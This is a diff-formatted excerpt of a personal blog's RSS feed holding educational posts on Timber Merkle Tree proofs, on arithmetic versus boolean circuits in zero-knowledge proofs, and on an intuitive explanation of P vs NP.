+<p><img class="post-img" loading="lazy" alt="Timber Merkle Tree showing on-chain frontier nodes and off-chain emitted nodes" src="https://ritik-agarwal50.github.io/assets/images/timber-merkle-tree-frontier.png" /></p>
+<p>In this example:</p>
+<ul>
+<li><code>L1</code>, <code>L3</code>, <code>L4</code>, <code>Hash(3-4)</code>, and its underlying off-frontier nodes are emitted and indexed off-chain.</li>
+<li><code>L2</code>, the relevant on-chain hashes, and the Merkle root are retained by the contract.</li>
+<li>The on-chain root continues to commit to both the on-chain and off-chain branches.</li>
+</ul>
+<h2 id="proving-that-a-leaf-belongs-to-the-tree">Proving That a Leaf Belongs to the Tree</h2>
+<p>A Merkle proof lets someone prove that a leaf belongs to a known Merkle tree without revealing the entire dataset.</p>
+<p>Assume we want to prove that <code>L3</code> is part of the tree.</p>
+<h3 id="1-collect-proof-components">1. Collect proof components</h3>
+<p>The verifier needs:</p>
+<ul>
+<li>The hash of <code>L3</code>.</li>
+<li>The sibling hash <code>L4</code>.</li>
+<li>The sibling subtree hash <code>Hash(1-2)</code> from the on-chain frontier.</li>
+<li>The on-chain Merkle root to compare against the reconstructed result.</li>
+</ul>
+<h3 id="2-retrieve-off-chain-data">2. Retrieve off-chain data</h3>
+<p><code>L3</code>, <code>L4</code>, and <code>Hash(3-4)</code> are available from the events emitted when those nodes were added. An indexer or database such as MongoDB can retrieve this data.</p>
+<h3 id="3-reconstruct-the-branch">3. Reconstruct the branch</h3>
+<p>First compute the right-side internal node:</p>
+<p><code>Hash(3-4) = Hash(L3 || L4)</code></p>
+<p>Then combine it with the on-chain sibling subtree:</p>
+<p><code>Merkle Root = Hash(Hash(1-2) || Hash(3-4))</code></p>
+<h3 id="4-verify-the-root">4. Verify the root</h3>
+<p>Compare the reconstructed root with the root stored by the contract. If they match, <code>L3</code> belongs to the tree committed on-chain.</p>
+<p>The left/right ordering of each sibling is part of the proof: changing the order changes the hash and should cause verification to fail.</p>
+<h2 id="why-use-this-design">Why Use This Design?</h2>
+<h3 id="gas-efficiency">Gas efficiency</h3>
+<p>Storing only the frontier and root on-chain reduces storage writes and therefore gas costs.</p>
+<h3 id="scalability">Scalability</h3>
+<p>As the tree grows, the contract updates a limited on-chain state while off-chain services index emitted nodes. This is useful when the application needs to manage a large number of leaves.</p>
+<h3 id="verifiable-off-chain-data">Verifiable off-chain data</h3>
+<p>Even though many nodes live off-chain, they remain accountable to the root stored on-chain. A valid proof must still reconstruct that root.</p>
+<h2 id="conclusion">Conclusion</h2>
+<p>The Timber Merkle Tree is a practical pattern for applications that need both efficient on-chain state and verifiable off-chain data. By retaining the Merkle root and a compact frontier in the contract, while emitting the rest of the structure as events, it can lower storage costs without giving up cryptographic verification.</p>]]></content:encoded>
+    </item>
+    <item>
+      <title>The Missing Link: How Circuits Connect P vs. NP to Zero Knowledge</title>
+      <link>https://ritik-agarwal50.github.io/posts/circuits-p-vs-np-zk.html</link>
+      <guid isPermaLink="true">https://ritik-agarwal50.github.io/posts/circuits-p-vs-np-zk.html</guid>
+      <pubDate>Sun, 02 Nov 2025 00:00:00 +0000</pubDate>
+      <description>Why NP problems are defined by efficient verification, how code becomes R1CS constraints, and why this equivalence is the bedrock of zero-knowledge proofs.</description>
+      <content:encoded><![CDATA[<p>In my last post, we discussed about the mind-bending world of P v NP. We talked about problems that are easy to solve (P) versus problems that are hard to solve (NP). We used Sudoku as our guiding example: finding the solution to a blank 9x9 grid is fiendishly difficult, but it's the perfect example of an NP problem.
+But there's a secret superpower hidden inside the "NP" name that i saved for today. This secret is the entire reason Zero-Knowledge Proofs (ZKPs) can even exist.
+<br></p>
+<h3 id="the-a-ha-moment-what-np-really-means">The "A-ha!" Moment: What "NP" Really Means</h3>
+<p>"NP" (Nondeterministic Polynomial time) is a computer science term, but for our purposes, it has a simple, powerful meaning:
+<br></p>
+<h3 id="np-problems-are-problems-whose-solutions-are-easy-to-verify">NP Problems are problems whose solutions are easy to verify.</h3>
+<p>This is the "a-ha" moment.
+<br>
+Think about your Sudoku puzzle. Starting at a blank grid is hard (really hard to solve). But if i give you a completed puzzle, you can check my work almost instantly. You just trace your finger down each row, each column, and each 3x3 box, checking for duplicates. This verification process is incredibly fast (easy to verify).
+<br>
+This is the entire foundation of ZKPs. A Zero-Knowledge Proof is not about solving the hard problem. It's about a Prover convincing a Verifier that they already have a valid solution (a "witness") that verifies correctly all without revealing the solution itself.
+<br>
+Isn't this cool??
+<br>
+But this raises the critical, multi-billion-dollar question: how do you formally "verify" a computation? You can't just trust someone's Python script. You need a formal, mathematical way to represent the program logic. This is where circuits come in.<br>
+<br></p>
+<h3 id="what-is-a-zk-circuit-the-cryptographic-contract">What is a ZK Circuit? The "Cryptographic Contract"</h3>
+<p>When we say "circuit" in the ZK world, we're not talking about a physical piece of silicon. A ZK circuit is a mathematical construct or an "encoding" of a program. Its entire job is to define the rule and logic to verify that a program was run correctly.
+This process of converting a program logic into a set of mathematical equations is called <b>Arithmetization</b>.<br>
+<br>
+Think of a ZK circuit as a "cryptographic contract." This contract is made of constraints a list of mathematical equations that must be true.</p>
+<ul>
+<li>Prover's Job: To create a valid proof, the prover must provide inputs that satisfy every single constraint in the contract.</li>
+<li>Verifier's Job: The Verifier just checks the proof, which confirms that the prover honored the contract.<br></li>
+</ul>
+<p>Let's use our Sudoku example. The "cryptographic contract" for a Sudoku circuit would be a set of mathematical constraints asserting:</p>
+<ol>
+<li>Rule 1: Every cell must contain a number between 1 and 9.</li>
+<li>Rule 2: Every number in a row must be unique.</li>
+<li>Rule 3: Every number in a column must be unique.</li>
+<li>Rule 4: Every number in a 3x3 box must be unique.<br></li>
+</ol>
+<p>A prover can prove they solved the puzzle by submitting their solution to this circuit. The proof generation process will only succeed if all the specified rules are satisfied. So, how do we write these rules? This brings us to the first, most intuitive "type" of circuit.
+<br></p>
+<h3 id="type-1-boolean-circuitsthe-intuitive-but-flawed-approach">Type 1: Boolean Circuits(The intuitive, but Flawed, Approach)</h3>
+<p>This is the circuit from your "Computer Science 101" class. It's a basic building block of all digital computers.</p>
+<ul>
+<li>Wires: Carry binary values (bits): 0 (False) or 1 (True).</li>
+<li>Gates: Perform logical operations: AND, OR, NOT.</li>
+</ul>
+<p>For ZK systems to understand this, we need to convert the logic into math. Let's make a simple logical statement: <code>(a AND b) OR (NOT c)</code>. Let's see how it became the set of math constraints:</p>
+<ol>
+<li>Force wires to be a boolean: First,  we need to make sure that a,b, and c are 0 or 1. We do this with the polynomial constraint: <code>x . (x - 1) === 0</code>.</li>
+</ol>
+<p>This equation wis only true if <code>x = 0</code> or <code>x = 1</code></p>
+<ol start="2">
+<li>Translate the Gates: <ul>
+<li><code>NOT c</code> becomes the equation: <code>(1 - c)</code></li>
+<li><code>a AND b</code> becomes the equation: <code>(a . b)</code></li>
+<li><code>X or Y</code> (complex one) becomes: <code>X + Y - (X . Y)</code></li>
+</ul>
+</li>
+</ol>
+<p>We can already see it is getting complicated. A simple <code>OR</code> statement becomes the three-term equation. Now just imagine a 3D Sudoku circuit that's <code>9 * 9 * 9 = 729</code> variables, just to describe the board we even write the uniqueness rules!</p>
+<h3 id="the-cons-why-boolean-circuits-are-a-bad-fit-for-zk">The Cons: Why Boolean Circuits Are a Bad Fit For ZK</h3>
+<p>If i want to describe the issue in a single word is inefficiency. Boolean circuits are "verbose". They force users to break every computation down to the bit level, which creates a "polynomial blow up" in the number of constraints.<br>
+Let's use a simple example: <br>
+Problem: prove: <code>a + b = c</code>, where a,b, and c are 32-bit numbers.<br></p>
+<ul>
+<li>In a Boolean Circuit: This is a nightmare. You can't just "add" them. You need to model the computation at the bit level. This means you would need <code>3 * 32 = 96</code> input wires and a massive, complex web of thousands of AND, OR, and NOT gates to build a "32-bit adder" circuit.</li>
+<li>The number of constraints becomes enormous, making the proof slow to generate and huge is size.<br>
+<br></li>
+</ul>
+<h3 id="type-2-arithmetic-circuits-the-zk-standard">Type 2: Arithmetic Circuits (The Zk Standard)</h3>
+<p>Instead of breaking everything down into bits, what if we could just do math directly? That;s exactly what an arithmetic circuit does. These are the standards for virtually all modern ZK proof systems.<br></p>
+<ul>
+<li>Wires: Carry numbers. Specifically, they carry elements from a "finite field," which is a fancy way of saying numbers that "wrap around" (like a clock) and don't have rounding errors.</li>
+<li>Gates: Perform arithmetic operations: ADD (+) and MUL (*)</li>
+</ul>
+<p>That's it, doesn't this look and sound simple? Yes, it is now we can write any program that you want to prove, no matter how complex it is, but it must be flattened into a list of simple addition and multiplication steps.<br></p>
+<h3 id="why-are-arithmetic-circuits-so-much-better">Why are arithmetic circuits so much better?</h3>
+<p>There are two Big reasons why we use these:<br></p>
+<ol>
+<li>Massive Efficiency: Let's revisit our <code>a + b = c</code> (with 32-bit numbers) example.<ul>
+<li>Boolean Circuit: needs 96+ wires and thousands of gates</li>
+<li>Arithmetic Circuit: 3 wires(a,b,c) and one single constraint: <code>a + b - c === 0</code><br></li>
+</ul>
+</li>
+</ol>
+<p>This reduces the circuit size drastically. This makes proofs for math operations millions of times more efficient.</p>
+<ol start="2">
+<li>Cryptographic alignment: The cryptography that secures most Zk proofs already operates over these finite fields.</li>
+</ol>
+<p>By using these arithmetic circuits, the computation you are proving and the cryptography you are using to prove it speak the same language. This is the perfect alignment that avoids messy, inefficient conversion and makes the whole system fast and practical.<br></p>
+<h3 id="conclusion-setting-up-our-next-step">Conclusion: Setting Up Our Next Step</h3>
+<p>Let's recap the journey.<br></p>
+<ol>
+<li>We started with P vs. NP and our Sudoku problem, discovering that NP's secret is that its solutions are easy to verify.</li>
+<li>We learned that to formally verify a program, we must encode its rules into a circuit—a set of mathematical constraints.</li>
+<li>We saw that the intuitive Boolean Circuit (AND/OR/NOT) is a dead end because it's horribly inefficient.</li>
+<li>We found the ZK standard: the Arithmetic Circuit (ADD/MUL), which is hyper-efficient and "aligns" perfectly with the underlying cryptography.</li>
+</ol>
+<p>We now have our big-picture tool. We know that we must "flatten" any program we want to prove into a long, messy list of simple ADD/MUL equations. But... how? How do we organize this list in a standard, efficient way that a real ZK proving system can actually use? <br>
+That is the job of a Constraint System. In my next post, we'll dive into Finite Fields and Modular Arithmetic, and later, we'll move to constraint systems with all the required knowledge.</p>]]></content:encoded>
+    </item>
+    <item>
+      <title>Is Genius a Bug? Cracking the Code of P vs NP</title>
+      <link>https://ritik-agarwal50.github.io/posts/p-vs-np.html</link>
+      <guid isPermaLink="true">https://ritik-agarwal50.github.io/posts/p-vs-np.html</guid>
+      <pubDate>Fri, 31 Oct 2025 00:00:00 +0000</pubDate>
+      <description>An intuitive look at P vs NP: is discovering a proof fundamentally harder than verifying one, and what would the world look like if P = NP?</description>
+      <content:encoded><![CDATA[<p>Imagine I gave you two Sudoku puzzles.
+<br>
+First, I gave you a completely filled-in grid and ask, "Is this a valid solution?" you could check it pretty quickly. A quick scan of the rows and columns and you's have your answer in a minute or two. It's a super simple, mechanical task.
+For the second, i gave you an empty grid and ask you, "Can you solve this?" That's a whole other story. You might stare it for hours, testing possibilities and try to solve it.<br>
+Here lies the heart of the biggest, most profound question in computer science and mathematics the P versus NP problem. Basically, it ask: is the 
+creative struggle of finding a solution fundamentally harder than the simple act of checking one? Or, to put in another way, could we create an
+algorithm to engineer luck and automate the very process of genius?<br>
+This isn't just a theoretical puzzle; it's one of the seven Millennium Prize problems, with a $1 MILLION prize for a solution. The answer to this can completely upend the technology, security, and our understanding of creativity itself. </p>
+<h3 id="okay-but-what-exactly-a-p-and-np">Okay! but what exactly a P and NP?</h3>
+<h3 id="here-is-a-quick-tour-of-this-computational-zoo">Here is a quick tour of this computational Zoo:</h3>
+<ul>
+<li><b>P (Polynomial Time):</b> Think of these as the easy problem. This doesn't mean they're simple, but these are problems that can be solved by the computer with a reasonable, predictable amount of time. As the problem get bigger, the time to solve the problem grows at a manageable, polynomial rate(think it as N^2 or N^3, assuming the reader knows what is time and space complexity). Sorting a list and finding the shortest path on a map are in P problems because they can be done in a reasonable and predictable time.<br></li>
+<li><b>NP (Nondeterministic Polynomial Time):</b> These are the "EASY-TO-CHECK" problems. Finding the solution can take an astronomically long time (exponential time, like 2^n), but if someone hands you a potential answer, you can verify it if it's correct in polynomial time. Our Sudoku puzzle is the classic example. So is the famous "Traveling Salesman Problem", finding the shortest possible route that visits a list of cities once. Verifying a proposed route is easy, but finding the best one is too hard.</li>
+</ul>
+<p>Every Problem in P is also in NP. If you can solve something quickly, you can certainly check a solution quickly (just solve it yourself and see if
+the answer matches). This will lead us a million-dollar question: DOES P EQUAL NP? Are these two classes actually the same? Is our inability to solve Sudoku quickly just a lack of human inventiveness, or is there a fundamental barrier that makes finding harder than checking?</p>
+<h3 id="the-world-if-pnp-a-computational-utopia">The World if P=NP: A Computational Utopia</h3>
+<p>If someone proves that P=NP, the world would change overnight in ways that make the invention of the internet looks like a small software update and the prover will be a millionaire. It would mean that for every problem with an easily verifiable solution, a clever, efficient algorithm to find that solution must exist. The consequences would be staggering.</p>
+<ul>
+<li><b>Cryptography Would Shatter:</b> The Entire foundation of modern internet security, which protects credit card numbers, email, and bank accounts et,c is built on problems that are easy to do one way but believed to be incredibly hard to reverse. If P=NP, these hard problems will be easy, and all the current encryption would be breakable.<br></li>
+<li><b>Genius Become An Algorithm:</b> The most profound change would be the automation of creativity. If there is no fundamental gap between recognizing a solution and finding it, then "creative leaps" could be systematized. We could generate elegant mathematical proofs, compose symphonies, and develop brilliant business ideas with the push of a button. As one computer scientist put it, "everyone who could appreciate a symphony would be Mozart".</li>
+</ul>
+<h3 id="the-world-if-p-np-the-status-quo-solidified">The World if P != NP: The Status Quo, Solidified</h3>
+<p>Most computer scientists believe that P does not equal NP. Which make sense because of the things which I told above. A proof of this would be less of a revolution and more of a confirmation of what we already suspect: some problems are just genuinely, irreducibly hard.
+What I think this wouldn't be defeat, it would validate the work of computer scientists who, for decades, have operated on this assumption. Is would mean our cryptographic system are built on a solid foundation. It would also underscore the importance of developing clever workarounds for hard problems, like approximation algorithms that find a good enough solution when the perfect one is out of reach.</p>]]></content:encoded>
+    </item>
+  </channel>
+</rss>
